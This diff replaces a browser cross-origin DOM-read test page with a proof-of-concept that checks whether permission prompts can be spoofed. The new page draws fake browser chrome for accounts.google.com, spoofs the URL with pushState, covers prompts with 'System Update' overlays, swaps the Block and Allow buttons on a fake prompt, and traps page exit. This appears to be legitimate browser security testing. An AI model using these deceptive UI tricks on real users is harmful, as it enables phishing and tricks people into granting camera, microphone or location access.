@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>UXSS Origin Isolation Test</title>
+    <title>Permission Prompt UI Spoofing Test</title>
     <style>
         body { font-family: monospace; background: #0a0a0a; color: #0f0; padding: 16px; }
         button { background: #1a1a1a; color: #0f0; border: 1px solid #0f0; padding: 10px 16px; font-family: monospace; cursor: pointer; border-radius: 4px; margin: 4px; }
@@ -13,104 +13,115 @@
         .s p { color: #666; font-size: 0.72em; margin: 0 0 8px; line-height: 1.4; }
         #log { background: #000; border: 1px solid #333; border-radius: 4px; padding: 10px; margin: 16px auto; max-width: 650px; max-height: 400px; overflow-y: auto; font-size: 0.72em; white-space: pre-wrap; text-align: left; }
         .c { color: #0ff; } .y { color: #ff0; } .r { color: #f44; } .g { color: #0f0; }
-        iframe { border: 1px solid #333; display: block; margin: 8px 0; }
     </style>
 </head>
 <body>
 
-<h2 style="color:#0ff;">UXSS Origin Isolation Test</h2>
-<p style="color:#666;font-size:0.75em;">
-    Tests whether browser enforces Same-Origin Policy between different origins.<br>
-    Origin A (this page) tries to access DOM/data of Origin B (cross-origin iframe/popup).<br>
-    Host this on artha231.github.io — Origin B uses example.com as a safe cross-origin target.
-</p>
+<h2 style="color:#0ff;">Permission Prompt UI Spoofing PoC</h2>
+<p style="color:#666;font-size:0.75em;">Tests whether the browser's permission dialog can be obscured, repositioned, or confused with page content via various techniques.</p>
 
+<!-- T1: Fullscreen + permission prompt -->
 <div class="s">
-    <h3>T1: Direct DOM Access on Cross-Origin Iframe</h3>
-    <p>Loads example.com in iframe, tries to read its document.title and document.cookie.</p>
+    <h3>T1: Fullscreen Overlay + Permission Prompt</h3>
+    <p>Enters fullscreen, draws a fake browser UI (address bar, tabs), then triggers a real
+       permission prompt. Can the user distinguish real from fake UI in fullscreen?</p>
     <button onclick="t1()">Run</button>
 </div>
 
+<!-- T2: Rapid origin change + permission -->
 <div class="s">
-    <h3>T2: about:blank Iframe → Navigate → Read DOM Race</h3>
-    <p>Creates about:blank iframe (same-origin), writes to it, navigates it cross-origin,
-       then tries to read DOM during transition. UXSS if readable after navigation.</p>
+    <h3>T2: pushState Origin Spoof + Permission</h3>
+    <p>Changes the URL bar via pushState to look like a trusted domain, then immediately
+       triggers a permission prompt. Does the prompt show the spoofed or real origin?</p>
     <button onclick="t2()">Run</button>
 </div>
 
+<!-- T3: Iframe permission + parent overlay -->
 <div class="s">
-    <h3>T3: Popup window.open + DOM Read Race</h3>
-    <p>Opens popup to about:blank (inherits origin), navigates to example.com,
-       tries to read popup DOM at various timings during navigation.</p>
+    <h3>T3: Iframe Permission + Parent CSS Overlay</h3>
+    <p>Triggers permission from a same-origin iframe while parent draws a CSS overlay
+       on top. Can page CSS cover the permission prompt?</p>
     <button onclick="t3()">Run</button>
 </div>
 
+<!-- T4: Multiple simultaneous permission prompts -->
 <div class="s">
-    <h3>T4: javascript: URI on Cross-Origin Iframe</h3>
-    <p>Tries to run javascript: URI on a cross-origin iframe. Should be blocked by SOP.</p>
+    <h3>T4: Permission Prompt Flood</h3>
+    <p>Fires 5 permission requests simultaneously (geo, notification, camera, mic, midi).
+       Does the browser queue them? Can a fake "Allow" button be positioned between prompts?</p>
     <button onclick="t4()">Run</button>
 </div>
 
+<!-- T5: Permission prompt during page scroll/animation -->
 <div class="s">
-    <h3>T5: Blob URL Iframe → Navigate Cross-Origin → DOM Access</h3>
-    <p>Creates blob: iframe (same-origin context), navigates it cross-origin,
-       tries DOM access during the transition window.</p>
+    <h3>T5: Scroll/Animation + Permission Timing</h3>
+    <p>Triggers permission prompt while rapidly scrolling the page and running CSS animations.
+       Does the prompt anchor correctly or can it be visually displaced?</p>
     <button onclick="t5()">Run</button>
 </div>
 
+<!-- T6: Window resize + permission race -->
 <div class="s">
-    <h3>T6: document.domain Relaxation</h3>
-    <p>Sets document.domain to parent domain, checks if cross-origin iframe
-       with same TLD becomes accessible. Legacy API — should be restricted.</p>
+    <h3>T6: Window Resize + Permission Prompt</h3>
+    <p>Resizes window/viewport while permission dialog is appearing. Does the prompt
+       reposition correctly, or can it be pushed off-screen?</p>
     <button onclick="t6()">Run</button>
 </div>
 
+<!-- T7: Fake permission prompt click-through -->
 <div class="s">
-    <h3>T7: postMessage Origin Validation</h3>
-    <p>Sends postMessage to cross-origin iframe. Checks if the iframe receives it
-       with the correct origin, and whether reply can leak data.</p>
+    <h3>T7: Fake Prompt Above Real Prompt</h3>
+    <p>Draws a fake "Block" button positioned where the real "Allow" is expected.
+       When user clicks fake "Block", does it hit the real "Allow" beneath?</p>
     <button onclick="t7()">Run</button>
 </div>
 
+<!-- T8: PiP + Permission + Fullscreen triple -->
 <div class="s">
-    <h3>T8: iframe srcdoc → location.replace Cross-Origin</h3>
-    <p>Creates srcdoc iframe (same-origin), immediately replaces location to cross-origin.
-       Tries DOM access during the srcdoc→cross-origin transition.</p>
+    <h3>T8: PiP + Permission + Fullscreen Triple Race</h3>
+    <p>Enters PiP, requests fullscreen, and triggers permission all at once.
+       Maximum UI confusion — which element takes focus?</p>
     <button onclick="t8()">Run</button>
+    <canvas id="pipCanvas" width="320" height="180" style="display:none;"></canvas>
+    <video id="pipVideo" playsinline muted style="display:none;width:160px;"></video>
 </div>
 
+<!-- T9: Permission during navigation transition -->
 <div class="s">
-    <h3>T9: History Back + DOM Read Race</h3>
-    <p>Iframe loads same-origin page, navigates cross-origin, calls history.back(),
-       tries to read DOM as it transitions back. Tests SOP enforcement during back-nav.</p>
+    <h3>T9: Permission During Cross-Origin Navigation</h3>
+    <p>Triggers permission, then immediately navigates to another origin. Does the
+       permission dialog persist? If granted, which origin receives it?</p>
     <button onclick="t9()">Run</button>
 </div>
 
+<!-- T10: Touch coordinate confusion -->
 <div class="s">
-    <h3>T10: Service Worker Fetch Intercept Cross-Origin</h3>
-    <p>Checks if a Service Worker can intercept and read a cross-origin fetch response
-       that wasn't served with CORS headers.</p>
+    <h3>T10: CSS Transform + Permission (Touch Target Confusion)</h3>
+    <p>Applies CSS transform (scale, translate, rotate) to the entire page while
+       permission prompt appears. Do touch coordinates match visual position?</p>
     <button onclick="t10()">Run</button>
 </div>
 
+<!-- T11: Notification permission with beforeunload -->
 <div class="s">
-    <h3>T11: window.open Name Channel Leak</h3>
-    <p>Opens popup with a window.name, navigates cross-origin, then back.
-       Tests if window.name persists across origins (known info leak vector).</p>
+    <h3>T11: Permission + beforeunload Trap</h3>
+    <p>Triggers permission, then sets up beforeunload to re-trigger if denied.
+       Can the user leave the page without granting permission?</p>
     <button onclick="t11()">Run</button>
+    <button onclick="t11stop()">Stop Trap</button>
 </div>
 
+<!-- T12: Transparency/opacity trick -->
 <div class="s">
-    <h3>T12: Cross-Origin CSS Property Read (CSS Exfil)</h3>
-    <p>Loads cross-origin page in iframe, tries getComputedStyle on its elements.
-       Should be blocked, but historically has had bypasses.</p>
+    <h3>T12: Transparent Iframe Over Permission Origin</h3>
+    <p>Places a transparent iframe from a different path over where the permission
+       prompt origin text appears. Does it visually hide the real origin?</p>
     <button onclick="t12()">Run</button>
 </div>
 
 <div style="margin-top:12px;">
     <button onclick="logEl.innerHTML=''">Clear</button>
     <button onclick="navigator.clipboard.writeText(logEl.textContent).then(()=>L('Copied.','g'))">Copy</button>
-    <button onclick="runAll()">Run All</button>
 </div>
 <div id="log"></div>
 
@@ -118,293 +129,359 @@
 const logEl = document.getElementById('log');
 function L(m,c){const d=document.createElement('div');if(c)d.className=c;d.textContent='['+new Date().toISOString().substr(11,12)+'] '+m;logEl.appendChild(d);logEl.scrollTop=logEl.scrollHeight;}
 
-const CROSS = 'https://example.com';
-const THIS_ORIGIN = location.origin;
+// cleanup helper
+let overlays = [];
+function addOverlay(el) { overlays.push(el); document.body.appendChild(el); }
+function clearOverlays() { overlays.forEach(el => { try{el.remove()}catch(e){} }); overlays = []; }
 
-function mkIframe(src, visible) {
-    const f = document.createElement('iframe');
-    if (visible) { f.style.cssText = 'width:300px;height:80px;'; }
-    else { f.style.cssText = 'width:1px;height:1px;opacity:0;position:fixed;'; }
-    if (src) f.src = src;
-    document.body.insertBefore(f, logEl);
-    setTimeout(() => { try{f.remove()}catch(e){} }, 12000);
-    return f;
-}
-
-function tryReadDOM(target, label) {
-    const reads = {};
-    try { reads.title = target.document.title; } catch(e) { reads.title = 'BLOCKED:'+e.name; }
-    try { reads.cookie = target.document.cookie; } catch(e) { reads.cookie = 'BLOCKED:'+e.name; }
-    try { reads.body = target.document.body.innerHTML.slice(0,80); } catch(e) { reads.body = 'BLOCKED:'+e.name; }
-    try { reads.href = target.location.href; } catch(e) { reads.href = 'BLOCKED:'+e.name; }
-
-    const leaked = Object.values(reads).some(v => !String(v).startsWith('BLOCKED'));
-    L(`[${label}] title:${reads.title}`, leaked?'r':'g');
-    L(`[${label}] cookie:${reads.cookie}`, leaked?'r':'g');
-    L(`[${label}] body:${reads.body}`, leaked?'r':'g');
-    L(`[${label}] href:${reads.href}`, leaked?'r':'g');
-    if (leaked) L('⚠ UXSS — Cross-origin DOM readable!','r');
-    else L('✓ SOP enforced — DOM blocked.','g');
-    return leaked;
-}
-
-// T1: direct cross-origin iframe DOM read
+// T1: Fullscreen + fake browser UI + permission
 function t1() {
-    L('=== T1: Direct DOM access on cross-origin iframe ===','c');
-    const f = mkIframe(CROSS, true);
-    f.onload = () => { tryReadDOM(f.contentWindow, 'T1'); };
-    setTimeout(() => tryReadDOM(f.contentWindow, 'T1-retry'), 3000);
+    L('=== T1: Fullscreen + fake UI + permission ===','c');
+    document.documentElement.requestFullscreen().then(() => {
+        L('Fullscreen entered.','y');
+        const overlay = document.createElement('div');
+        overlay.id = 't1overlay';
+        overlay.innerHTML = `
+            <div style="position:fixed;top:0;left:0;right:0;height:56px;background:#202124;z-index:999999;display:flex;align-items:center;padding:0 12px;font-family:sans-serif;">
+                <div style="color:#9aa0a6;font-size:14px;margin-right:8px;">←</div>
+                <div style="flex:1;background:#303134;border-radius:20px;height:32px;display:flex;align-items:center;padding:0 12px;">
+                    <span style="color:#9aa0a6;font-size:12px;">🔒</span>
+                    <span style="color:#e8eaed;font-size:13px;margin-left:8px;font-family:sans-serif;">accounts.google.com</span>
+                </div>
+                <div style="color:#9aa0a6;font-size:18px;margin-left:12px;">⋮</div>
+            </div>
+            <div style="position:fixed;top:56px;left:0;right:0;bottom:0;background:#fff;z-index:999998;padding:80px 20px;text-align:center;font-family:sans-serif;color:#202124;">
+                <h2 style="font-size:18px;">Sign in to continue</h2>
+                <p style="color:#5f6368;font-size:14px;">This site needs your location to verify your identity.</p>
+            </div>
+        `;
+        addOverlay(overlay);
+
+        setTimeout(() => {
+            L('Triggering REAL permission prompt over fake UI...','y');
+            navigator.geolocation.getCurrentPosition(
+                () => L('⚠ Geolocation GRANTED while fake UI was showing!','r'),
+                () => L('Geolocation denied.','g')
+            );
+            L('CHECK: Can user tell real prompt from fake browser chrome?','y');
+        }, 500);
+
+        setTimeout(() => {
+            clearOverlays();
+            if (document.fullscreenElement) document.exitFullscreen();
+        }, 15000);
+    }).catch(e => L('Fullscreen failed: '+e.message,'r'));
 }
 
-// T2: about:blank → navigate → read race
+// T2: pushState + permission
 function t2() {
-    L('=== T2: about:blank → cross-origin nav → DOM read race ===','c');
-    const f = mkIframe('about:blank');
-    // write while same-origin
+    L('=== T2: pushState spoof + permission ===','c');
+    const orig = location.href;
     try {
-        f.contentDocument.write('<html><body id="test">same-origin-content</body></html>');
-        L('Wrote to about:blank (same-origin): OK','c');
-    } catch(e) { L('Write failed: '+e.message,'r'); }
+        history.pushState(null, '', '/accounts/google/security-check');
+        L('URL bar now shows: ' + location.href,'y');
+    } catch(e) { L('pushState failed: '+e.message,'g'); }
 
-    // read before nav
-    tryReadDOM(f.contentWindow, 'T2-before');
-
-    // navigate cross-origin
-    f.src = CROSS;
-
-    // try reading at various points during navigation
-    tryReadDOM(f.contentWindow, 'T2-immediate');
-    queueMicrotask(() => tryReadDOM(f.contentWindow, 'T2-microtask'));
-    requestAnimationFrame(() => tryReadDOM(f.contentWindow, 'T2-raf'));
-    setTimeout(() => tryReadDOM(f.contentWindow, 'T2-10ms'), 10);
-    setTimeout(() => tryReadDOM(f.contentWindow, 'T2-100ms'), 100);
-    setTimeout(() => tryReadDOM(f.contentWindow, 'T2-1s'), 1000);
+    navigator.geolocation.getCurrentPosition(
+        () => { L('⚠ Geolocation GRANTED with spoofed URL path!','r'); history.replaceState(null,'',orig); },
+        () => { L('Geolocation denied.','g'); history.replaceState(null,'',orig); }
+    );
+    L('CHECK: Does permission prompt show the spoofed path or real origin?','y');
 }
 
-// T3: popup DOM read race
+// T3: Iframe permission + parent overlay
 function t3() {
-    L('=== T3: Popup about:blank → cross-origin → DOM read race ===','c');
-    const w = window.open('about:blank');
-    if (!w) { L('Popup blocked.','r'); return; }
+    L('=== T3: Iframe permission + CSS overlay ===','c');
+    const f = document.createElement('iframe');
+    f.style.cssText = 'position:fixed;top:0;left:0;width:100%;height:100%;border:0;z-index:1;';
+    f.srcdoc = `<script>
+        setTimeout(function(){
+            navigator.geolocation.getCurrentPosition(
+                function(){ parent.postMessage('geo-granted','*'); },
+                function(){ parent.postMessage('geo-denied','*'); }
+            );
+        }, 300);
+    <\/script>`;
+    addOverlay(f);
 
-    w.document.write('<html><body>opener-content</body></html>');
-    tryReadDOM(w, 'T3-about:blank');
-
-    w.location.href = CROSS;
-
-    tryReadDOM(w, 'T3-immediate');
-    queueMicrotask(() => tryReadDOM(w, 'T3-microtask'));
-    setTimeout(() => tryReadDOM(w, 'T3-50ms'), 50);
-    setTimeout(() => tryReadDOM(w, 'T3-500ms'), 500);
-    setTimeout(() => { tryReadDOM(w, 'T3-2s'); w.close(); }, 2000);
-}
-
-// T4: javascript: URI on cross-origin iframe
-function t4() {
-    L('=== T4: javascript: URI on cross-origin iframe ===','c');
-    const f = mkIframe(CROSS);
-    f.onload = () => {
-        try {
-            f.src = 'javascript:parent.postMessage(document.cookie,"*")';
-            L('javascript: URI set on cross-origin iframe','y');
-        } catch(e) { L('javascript: URI blocked: '+e.message,'g'); }
-
-        try {
-            f.contentWindow.location = 'javascript:void(parent.postMessage(document.domain,"*"))';
-            L('javascript: via contentWindow.location set','y');
-        } catch(e) { L('javascript: via location blocked: '+e.message,'g'); }
-    };
+    // overlay on top
+    const cover = document.createElement('div');
+    cover.style.cssText = 'position:fixed;top:0;left:0;right:0;bottom:0;z-index:999999;background:rgba(0,0,0,0.85);display:flex;align-items:center;justify-content:center;font-family:sans-serif;';
+    cover.innerHTML = '<div style="background:#fff;padding:24px;border-radius:12px;text-align:center;max-width:300px;"><h3 style="color:#202124;margin:0 0 8px;">System Update</h3><p style="color:#5f6368;font-size:14px;">Tap "Allow" to continue the update.</p></div>';
+    addOverlay(cover);
 
     window.addEventListener('message', function h(e) {
-        if (e.origin === THIS_ORIGIN) return;
-        L('⚠ UXSS — javascript: URI executed in cross-origin context! Data: '+e.data,'r');
-        window.removeEventListener('message',h);
+        if (e.data === 'geo-granted') { L('⚠ Permission GRANTED while overlay was covering the prompt!','r'); window.removeEventListener('message',h); }
+        if (e.data === 'geo-denied') { L('Permission denied.','g'); window.removeEventListener('message',h); }
     });
-    setTimeout(() => L('T4: No cross-origin message received (correct).','g'), 3000);
+
+    L('CHECK: Does the CSS overlay cover/obscure the real permission prompt?','y');
+    setTimeout(clearOverlays, 12000);
 }
 
-// T5: blob iframe → navigate → DOM
-function t5() {
-    L('=== T5: blob: iframe → cross-origin nav → DOM race ===','c');
-    const html = '<html><body id="b">blob-content</body></html>';
-    const b = new Blob([html],{type:'text/html'});
-    const u = URL.createObjectURL(b);
-    const f = mkIframe(u);
+// T4: Permission flood
+function t4() {
+    L('=== T4: 5 permission requests simultaneously ===','c');
+    const results = {};
 
-    f.onload = () => {
-        tryReadDOM(f.contentWindow, 'T5-blob');
-        f.src = CROSS;
-        tryReadDOM(f.contentWindow, 'T5-immediate');
-        queueMicrotask(() => tryReadDOM(f.contentWindow, 'T5-microtask'));
-        setTimeout(() => tryReadDOM(f.contentWindow, 'T5-100ms'), 100);
-        setTimeout(() => tryReadDOM(f.contentWindow, 'T5-1s'), 1000);
-    };
-}
+    navigator.geolocation.getCurrentPosition(
+        () => { results.geo = 'granted'; report(); },
+        () => { results.geo = 'denied'; report(); }
+    );
+    Notification.requestPermission().then(r => { results.notif = r; report(); });
+    navigator.mediaDevices.getUserMedia({video:true})
+        .then(s => { results.cam = 'granted'; s.getTracks().forEach(t=>t.stop()); report(); })
+        .catch(() => { results.cam = 'denied'; report(); });
+    navigator.mediaDevices.getUserMedia({audio:true})
+        .then(s => { results.mic = 'granted'; s.getTracks().forEach(t=>t.stop()); report(); })
+        .catch(() => { results.mic = 'denied'; report(); });
+    if (navigator.requestMIDIAccess) {
+        navigator.requestMIDIAccess({sysex:true})
+            .then(() => { results.midi = 'granted'; report(); })
+            .catch(() => { results.midi = 'denied'; report(); });
+    } else { results.midi = 'n/a'; }
 
-// T6: document.domain
-function t6() {
-    L('=== T6: document.domain relaxation ===','c');
-    L('Current origin: '+THIS_ORIGIN,'c');
-    try {
-        const parts = location.hostname.split('.');
-        const parent = parts.slice(-2).join('.');
-        document.domain = parent;
-        L('document.domain set to: '+document.domain,'y');
-    } catch(e) {
-        L('document.domain blocked: '+e.message,'g');
-        L('(Expected in modern browsers — feature is deprecated)','g');
+    let reported = 0;
+    function report() {
+        reported++;
+        if (reported >= 4) {
+            L('Results: ' + JSON.stringify(results),'y');
+            const granted = Object.values(results).filter(v=>v==='granted').length;
+            L(granted > 1 ? '⚠ Multiple permissions granted in flood!' : '✓ Browser handled flood correctly.', granted > 1 ? 'r' : 'g');
+            L('CHECK: Were prompts queued properly? Could user confuse which is which?','y');
+        }
     }
 }
 
-// T7: postMessage origin check
+// T5: Scroll + animation + permission
+function t5() {
+    L('=== T5: Scroll/animation + permission ===','c');
+
+    // create tall scrollable content
+    const spacer = document.createElement('div');
+    spacer.style.cssText = 'height:5000px;';
+    addOverlay(spacer);
+
+    // start rapid scroll
+    let scrolling = true;
+    let pos = 0;
+    function scroll() {
+        if (!scrolling) return;
+        pos += 20;
+        window.scrollTo(0, pos % 5000);
+        requestAnimationFrame(scroll);
+    }
+    scroll();
+
+    // animate body
+    document.body.style.transition = 'transform 0.1s';
+    const anim = setInterval(() => {
+        document.body.style.transform = `translateY(${Math.random()*10-5}px)`;
+    }, 100);
+
+    setTimeout(() => {
+        navigator.geolocation.getCurrentPosition(
+            () => L('⚠ Permission GRANTED during scroll/animation!','r'),
+            () => L('Permission denied.','g')
+        );
+        L('CHECK: Did prompt anchor correctly or was it visually displaced?','y');
+    }, 300);
+
+    setTimeout(() => {
+        scrolling = false;
+        clearInterval(anim);
+        document.body.style.transform = '';
+        window.scrollTo(0, 0);
+        clearOverlays();
+    }, 10000);
+}
+
+// T6: Viewport resize + permission
+function t6() {
+    L('=== T6: Viewport resize + permission ===','c');
+    const meta = document.querySelector('meta[name=viewport]');
+    const origContent = meta ? meta.content : '';
+
+    // trigger permission
+    navigator.geolocation.getCurrentPosition(
+        () => L('Geolocation granted.','y'),
+        () => L('Geolocation denied.','g')
+    );
+
+    // rapidly change viewport
+    let count = 0;
+    const resizer = setInterval(() => {
+        count++;
+        if (meta) {
+            meta.content = count % 2 === 0
+                ? 'width=device-width, initial-scale=0.5'
+                : 'width=device-width, initial-scale=2.0';
+        }
+        if (count > 20) {
+            clearInterval(resizer);
+            if (meta) meta.content = origContent;
+        }
+    }, 100);
+
+    L('CHECK: Does rapid viewport change displace the permission prompt?','y');
+}
+
+// T7: Fake prompt click-through
 function t7() {
-    L('=== T7: postMessage to cross-origin iframe ===','c');
-    const f = mkIframe(CROSS);
-    f.onload = () => {
-        f.contentWindow.postMessage('ping-from-'+THIS_ORIGIN, '*');
-        L('postMessage sent to cross-origin iframe','c');
-        L('CHECK: If iframe had a listener, would it validate origin?','y');
-    };
+    L('=== T7: Fake prompt over real prompt ===','c');
 
-    // also try targeted origin
+    // trigger real prompt
+    navigator.geolocation.getCurrentPosition(
+        () => L('⚠ Geolocation GRANTED — did user click fake or real button?','r'),
+        () => L('Geolocation denied.','g')
+    );
+
+    // draw fake prompt on top
     setTimeout(() => {
-        try {
-            f.contentWindow.postMessage('targeted', CROSS);
-            L('Targeted postMessage sent to '+CROSS,'c');
-        } catch(e) { L('Targeted postMessage failed: '+e.message,'r'); }
-    }, 1000);
+        const fake = document.createElement('div');
+        fake.style.cssText = 'position:fixed;bottom:0;left:0;right:0;background:#fff;z-index:999999;padding:16px;font-family:sans-serif;box-shadow:0 -2px 10px rgba(0,0,0,0.3);';
+        fake.innerHTML = `
+            <div style="color:#202124;font-size:14px;margin-bottom:12px;">
+                <strong>${location.hostname}</strong> wants to know your location
+            </div>
+            <div style="display:flex;justify-content:flex-end;gap:12px;">
+                <button onclick="this.parentElement.parentElement.remove()" style="padding:8px 16px;background:#1a73e8;color:#fff;border:none;border-radius:4px;font-size:14px;cursor:pointer;">Block</button>
+                <button onclick="this.parentElement.parentElement.remove()" style="padding:8px 16px;background:#e8e8e8;color:#202124;border:none;border-radius:4px;font-size:14px;cursor:pointer;">Allow</button>
+            </div>
+        `;
+        addOverlay(fake);
+        L('Fake prompt drawn — "Block" label is where "Allow" usually is.','y');
+        L('CHECK: If user taps fake "Block", does it hit real "Allow" beneath?','y');
+    }, 100);
+
+    setTimeout(clearOverlays, 15000);
 }
 
-// T8: srcdoc → location.replace cross-origin
+// T8: PiP + Permission + Fullscreen
 function t8() {
-    L('=== T8: srcdoc → location.replace race ===','c');
-    const f = document.createElement('iframe');
-    f.style.cssText = 'width:1px;height:1px;opacity:0;position:fixed;';
-    f.srcdoc = '<html><body id="srcdoc-body">srcdoc-content</body></html>';
-    document.body.insertBefore(f, logEl);
+    L('=== T8: PiP + Permission + Fullscreen triple ===','c');
 
-    f.onload = () => {
-        tryReadDOM(f.contentWindow, 'T8-srcdoc');
-        try {
-            f.contentWindow.location.replace(CROSS);
-            L('location.replace to cross-origin fired','c');
-        } catch(e) { L('location.replace blocked: '+e.message,'g'); }
+    const canvas = document.getElementById('pipCanvas');
+    const ctx = canvas.getContext('2d');
+    const video = document.getElementById('pipVideo');
 
-        tryReadDOM(f.contentWindow, 'T8-immediate');
-        queueMicrotask(() => tryReadDOM(f.contentWindow, 'T8-microtask'));
-        setTimeout(() => tryReadDOM(f.contentWindow, 'T8-500ms'), 500);
-        setTimeout(() => tryReadDOM(f.contentWindow, 'T8-2s'), 2000);
-    };
-    setTimeout(() => f.remove(), 10000);
+    let f = 0;
+    function draw() { f++; ctx.fillStyle='#111'; ctx.fillRect(0,0,320,180); ctx.fillStyle='#0f0'; ctx.font='14px monospace'; ctx.fillText('PiP SPOOF TEST f'+f,10,20); requestAnimationFrame(draw); }
+    draw();
+    video.srcObject = canvas.captureStream(30);
+    video.play().then(() => {
+        // fire all three
+        video.requestPictureInPicture()
+            .then(() => L('PiP entered.','y'))
+            .catch(e => L('PiP failed: '+e.message,'r'));
+
+        document.documentElement.requestFullscreen()
+            .then(() => L('Fullscreen entered.','y'))
+            .catch(e => L('Fullscreen failed: '+e.message,'g'));
+
+        navigator.geolocation.getCurrentPosition(
+            () => L('⚠ Geolocation GRANTED during PiP+fullscreen chaos!','r'),
+            () => L('Geolocation denied.','g')
+        );
+
+        L('CHECK: Which UI element won? Is PiP covering the prompt?','y');
+        L('CHECK: Can user see real browser chrome or only fake fullscreen?','y');
+
+        setTimeout(() => {
+            if (document.fullscreenElement) document.exitFullscreen();
+            if (document.pictureInPictureElement) document.exitPictureInPicture();
+        }, 12000);
+    }).catch(e => L('Video failed: '+e.message,'r'));
 }
 
-// T9: history.back DOM read race
+// T9: Permission during navigation
 function t9() {
-    L('=== T9: history.back + DOM read race ===','c');
-    const f = mkIframe('about:blank');
-
-    let step = 0;
-    f.onload = () => {
-        step++;
-        if (step === 1) {
-            // about:blank loaded — navigate cross
-            f.src = CROSS;
-        } else if (step === 2) {
-            // cross-origin loaded — go back
-            L('Cross-origin loaded. Calling history.back()...','c');
-            f.contentWindow.history.back();
-            // race reads
-            tryReadDOM(f.contentWindow, 'T9-immediate');
-            queueMicrotask(() => tryReadDOM(f.contentWindow, 'T9-microtask'));
-            setTimeout(() => tryReadDOM(f.contentWindow, 'T9-100ms'), 100);
-        } else if (step === 3) {
-            L('Back navigation complete.','c');
-            tryReadDOM(f.contentWindow, 'T9-after-back');
-        }
-    };
-}
-
-// T10: SW cross-origin fetch
-function t10() {
-    L('=== T10: Cross-origin fetch without CORS ===','c');
-    fetch(CROSS, { mode: 'no-cors' }).then(r => {
-        L('no-cors fetch status: '+r.status+' type:'+r.type,'c');
-        return r.text().then(t => {
-            L('Response body readable: '+t.slice(0,80),'r');
-            L('⚠ Cross-origin response body leaked!','r');
-        }).catch(e => {
-            L('Response body blocked (opaque): '+e.message,'g');
-        });
-    }).catch(e => L('Fetch failed: '+e.message,'g'));
-
-    // also try with cors mode (should fail without server headers)
-    fetch(CROSS, { mode: 'cors' }).then(r => {
-        return r.text().then(t => {
-            L('CORS fetch body: '+t.slice(0,80),'r');
-        });
-    }).catch(e => L('CORS fetch correctly blocked: '+e.name,'g'));
-}
-
-// T11: window.name persistence
-function t11() {
-    L('=== T11: window.name cross-origin persistence ===','c');
-    const w = window.open('about:blank');
-    if (!w) { L('Popup blocked.','r'); return; }
-
-    w.name = 'SECRET_DATA_LEAK_TEST';
-    L('Set window.name on about:blank: '+w.name,'c');
-
-    w.location.href = CROSS;
+    L('=== T9: Permission + immediate cross-origin navigation ===','c');
+    navigator.geolocation.getCurrentPosition(
+        () => L('⚠ Permission granted — but to which origin?','r'),
+        () => L('Permission denied/cancelled by navigation.','g')
+    );
     setTimeout(() => {
-        try {
-            const name = w.name;
-            if (name === 'SECRET_DATA_LEAK_TEST') {
-                L('⚠ window.name persisted across origins: "'+name+'"','r');
-                L('Info leak — data set on origin A readable after nav to origin B','r');
-            } else {
-                L('window.name cleared on cross-origin nav: "'+name+'"','g');
-            }
-        } catch(e) {
-            L('window.name read blocked: '+e.message,'g');
-        }
-        w.close();
-    }, 2000);
+        L('Navigating to example.com...','y');
+        L('CHECK: Does permission dialog persist on new page?','y');
+        window.location.href = 'https://example.com';
+    }, 100);
 }
 
-// T12: cross-origin getComputedStyle
+// T10: CSS transform + permission
+function t10() {
+    L('=== T10: CSS transform + permission ===','c');
+
+    document.body.style.transform = 'scale(0.7) rotate(3deg) translateY(-50px)';
+    document.body.style.transformOrigin = 'top left';
+    L('Body transformed: scale(0.7) rotate(3deg) translateY(-50px)','y');
+
+    setTimeout(() => {
+        navigator.geolocation.getCurrentPosition(
+            () => L('⚠ Permission GRANTED while page was transformed!','r'),
+            () => L('Permission denied.','g')
+        );
+        L('CHECK: Does prompt appear at correct position despite transform?','y');
+        L('CHECK: Do touch targets match visual positions?','y');
+    }, 300);
+
+    setTimeout(() => { document.body.style.transform = ''; }, 12000);
+}
+
+// T11: Permission + beforeunload trap
+let t11active = false;
+function t11() {
+    L('=== T11: Permission + beforeunload trap ===','c');
+    t11active = true;
+
+    Notification.requestPermission().then(r => {
+        L('Notification: ' + r,'y');
+    });
+
+    window.addEventListener('beforeunload', function t11handler(e) {
+        if (!t11active) { window.removeEventListener('beforeunload', t11handler); return; }
+        e.preventDefault();
+        e.returnValue = '';
+        // try to re-trigger permission on next page load attempt
+        navigator.geolocation.getCurrentPosition(() => {}, () => {});
+        L('beforeunload trapped — re-triggered permission','r');
+    });
+
+    L('CHECK: Can user leave page without granting? Does trap re-prompt?','y');
+}
+function t11stop() {
+    t11active = false;
+    L('T11 trap disabled.','g');
+}
+
+// T12: Transparent iframe over origin text
 function t12() {
-    L('=== T12: Cross-origin CSS property read ===','c');
-    const f = mkIframe(CROSS);
-    f.onload = () => {
-        try {
-            const el = f.contentDocument.body;
-            const style = f.contentWindow.getComputedStyle(el);
-            L('⚠ getComputedStyle on cross-origin: color='+style.color,'r');
-        } catch(e) {
-            L('getComputedStyle blocked: '+e.name,'g');
-        }
+    L('=== T12: Transparent iframe overlay ===','c');
 
-        try {
-            const links = f.contentDocument.querySelectorAll('a');
-            L('⚠ querySelectorAll on cross-origin: '+links.length+' links found','r');
-        } catch(e) {
-            L('querySelectorAll blocked: '+e.name,'g');
-        }
-    };
+    // trigger permission
+    navigator.geolocation.getCurrentPosition(
+        () => L('Geolocation result received.','y'),
+        () => L('Geolocation denied.','g')
+    );
+
+    // overlay at top where origin text typically appears
+    const overlay = document.createElement('div');
+    overlay.style.cssText = 'position:fixed;top:0;left:0;right:0;height:120px;z-index:999999;pointer-events:none;display:flex;align-items:center;justify-content:center;';
+    overlay.innerHTML = `
+        <div style="background:rgba(255,255,255,0.97);padding:4px 12px;border-radius:4px;font-family:sans-serif;font-size:13px;color:#202124;">
+            🔒 accounts.google.com
+        </div>
+    `;
+    addOverlay(overlay);
+    L('Overlay with fake origin text placed at top of viewport.','y');
+    L('CHECK: Does it cover the real origin in the permission prompt?','y');
+
+    setTimeout(clearOverlays, 12000);
 }
 
-// Run all
-async function runAll() {
-    L('═══ RUNNING ALL ═══','c');
-    const tests = [t1,t2,t4,t5,t6,t7,t8,t10,t12];
-    for (const t of tests) { t(); await new Promise(r=>setTimeout(r,1500)); }
-    L('Popup tests (T3,T9,T11) skipped in batch — run manually.','y');
-}
-
-L('UXSS Origin Isolation Test loaded.','c');
-L('Origin A (this page): '+THIS_ORIGIN,'c');
-L('Origin B (target): '+CROSS,'c');
-L('UA: '+navigator.userAgent,'c');
+L('Permission Prompt UI Spoofing PoC loaded.','c');
+L('Origin: ' + location.origin,'c');
+L('UA: ' + navigator.userAgent,'c');
 </script>
